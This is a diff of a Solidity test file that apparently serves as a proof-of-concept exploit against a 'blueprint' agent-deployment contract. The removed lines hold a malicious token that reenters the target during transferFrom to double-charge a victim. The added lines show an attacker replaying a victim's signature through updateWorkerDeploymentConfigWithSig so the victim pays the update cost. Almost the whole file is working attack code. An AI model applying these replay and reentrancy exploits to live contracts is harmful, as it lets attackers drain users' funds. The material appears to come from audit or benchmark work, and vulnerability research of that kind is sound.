@@ -2,132 +2,73 @@
 pragma solidity ^0.8.26;
 import "./ExhibitHarness.sol";
 
-contract MaliciousToken_112_L13_r1 {
-    mapping(address => uint256) public balances;
-    address public immutable target;
-    bytes public reentryData;
-    bool public fired;
-
-    constructor(address t) {
-        target = t;
-    }
-
-    function mint(address to, uint256 amt) external {
-        balances[to] += amt;
-    }
-
-    function setReentryData(bytes calldata d) external {
-        reentryData = d;
-    }
-
-    function transferFrom(address from, address to, uint256 amount) external returns (bool) {
-        require(balances[from] >= amount, "mt: balance");
-        if (!fired) {
-            fired = true;
-            (bool ok,) = target.call(reentryData);
-            require(ok, "mt: reentry failed");
-        }
-        balances[from] -= amount;
-        balances[to] += amount;
-        return true;
-    }
-
-    function transfer(address to, uint256 amount) external returns (bool) {
-        require(balances[msg.sender] >= amount, "mt: balance");
-        balances[msg.sender] -= amount;
-        balances[to] += amount;
-        return true;
-    }
-
-    function balanceOf(address a) external view returns (uint256) {
-        return balances[a];
-    }
-
-    function allowance(address, address) external pure returns (uint256) {
-        return type(uint256).max;
-    }
-
-    function totalSupply() external pure returns (uint256) {
-        return 0;
-    }
-}
-
 contract Exploit_112_L13_r1 is ExhibitHarness {
-    address alice;
-    address bob = address(0xB0B);
-    address worker;
-    MaliciousToken_112_L13_r1 malToken;
-    bytes32 reqId;
-    bytes sig1;
-    string config1 = "config-v1";
-    uint256 malCost = 5 ether;
+    uint256 internal constant PK = 0xA11CE;
+    address internal victim;
+    address internal attacker;
+    address internal worker;
+    bytes32 internal projectId;
+    bytes32 internal requestID;
+    bytes internal sig;
+    string internal base64Proposal;
+    string internal serverURL;
 
     function exploit() internal override {
+        victim = vm.addr(PK);
+        attacker = address(0xB0B);
+        worker = address(0x4d6585D89F889F29f77fd7Dd71864269BA1B31df);
+        base64Proposal = "base64Proposal";
+        serverURL = "app.crestal.network";
+        projectId = keccak256("project1");
+
         _impact("token_decimals", 18);
-        _impact("cond_admin_action", 1); // admin must whitelist the malicious payment token
+        _impact("cond_victim_signature", 1);
 
-        alice = vm.addr(0xA11CE);
-        worker = workerAddress;
-        malToken = new MaliciousToken_112_L13_r1(address(blueprint));
-
-        setupDeployment();
-        firstUpdateAndProof();
-
-        // attacker preparations
-        malToken.mint(alice, 100 ether);
-        bytes memory data = abi.encodeCall(
-            blueprint.updateWorkerDeploymentConfigWithSig,
-            (address(malToken), projectId, reqId, config1, sig1)
-        );
-        malToken.setReentryData(data);
-
-        _victim(alice);
-        _attacker(bob);
-        _protocol(address(blueprint));
-        _measureToken(address(malToken));
-
-        uint256 aliceBefore = malToken.balanceOf(alice);
-        // status must be GeneratedProof (5) before the attack
-        assertEq(uint256(blueprint.requestDeploymentStatus(reqId).status), 5, "precondition: not GeneratedProof");
-
-        // Bob replays Alice's old signature; payment reenters via malicious token callback
-        vm.prank(bob);
-        blueprint.updateWorkerDeploymentConfigWithSig(address(malToken), projectId, reqId, config1, sig1);
-
-        // reentrancy caused a double charge of the victim
-        assertEq(aliceBefore - malToken.balanceOf(alice), 2 * malCost, "no double charge via reentrancy");
-        // status was reset from GeneratedProof back to Pickup
-        assertEq(uint256(blueprint.requestDeploymentStatus(reqId).status), 2, "status not reset to Pickup");
-
-        // worker can now overwrite the recorded deployment proof with an older one
-        vm.prank(worker);
-        blueprint.submitProofOfDeployment(projectId, reqId, "old-proof");
-        assertEq(blueprint.getDeploymentProof(reqId), "old-proof", "proof not overwritten");
+        _setup();
+        _register();
+        _createAgent();
+        _pickupAndReplay();
     }
 
-    function setupDeployment() private {
+    function _setup() internal {
         blueprint.addPaymentAddress(address(mockToken));
-        vm.startPrank(alice);
-        mockToken.mint(alice, 1000 ether);
+        blueprint.setCreateAgentTokenCost(address(mockToken), 0);
+        blueprint.setUpdateCreateAgentTokenCost(address(mockToken), 100e18);
+
+        mockToken.mint(victim, 1000e18);
+        vm.prank(victim);
         mockToken.approve(address(blueprint), type(uint256).max);
-        reqId = blueprint.createAgentWithToken(projectId, "proposal", address(0), "https://server", address(mockToken));
-        vm.stopPrank();
-        vm.prank(worker);
-        blueprint.submitDeploymentRequest(projectId, reqId);
-        vm.prank(worker);
-        blueprint.submitProofOfDeployment(projectId, reqId, "proof-1");
     }
 
-    function firstUpdateAndProof() private {
-        blueprint.setUpdateCreateAgentTokenCost(address(mockToken), 1 ether);
-        (sig1,) = generateSignature(projectId, config1, "app.crestal.network");
-        vm.prank(alice);
-        blueprint.updateWorkerDeploymentConfigWithSig(address(mockToken), projectId, reqId, config1, sig1);
-        vm.prank(worker);
-        blueprint.submitProofOfDeployment(projectId, reqId, "proof-2");
+    function _register() internal {
+        _victim(victim);
+        _attacker(attacker);
+        _protocol(address(blueprint));
+    }
 
-        // attacker gets the malicious token registered as a payment token
-        blueprint.addPaymentAddress(address(malToken));
-        blueprint.setUpdateCreateAgentTokenCost(address(malToken), malCost);
+    function _createAgent() internal {
+        bytes32 digest = blueprint.getRequestDeploymentDigest(projectId, base64Proposal, serverURL);
+        (uint8 v, bytes32 r, bytes32 s) = vm.sign(PK, digest);
+        sig = abi.encodePacked(r, s, v);
+
+        vm.prank(attacker);
+        requestID = blueprint.createAgentWithTokenWithSig(
+            projectId, base64Proposal, address(0), serverURL, address(mockToken), sig
+        );
+    }
+
+    function _pickupAndReplay() internal {
+        vm.prank(worker);
+        blueprint.submitDeploymentRequest(projectId, requestID);
+
+        uint256 victimBefore = mockToken.balanceOf(victim);
+
+        vm.prank(attacker);
+        blueprint.updateWorkerDeploymentConfigWithSig(
+            address(mockToken), projectId, requestID, base64Proposal, sig
+        );
+
+        uint256 victimAfter = mockToken.balanceOf(victim);
+        assertEq(victimBefore - victimAfter, 100e18, "victim charged update cost via replay");
     }
 }
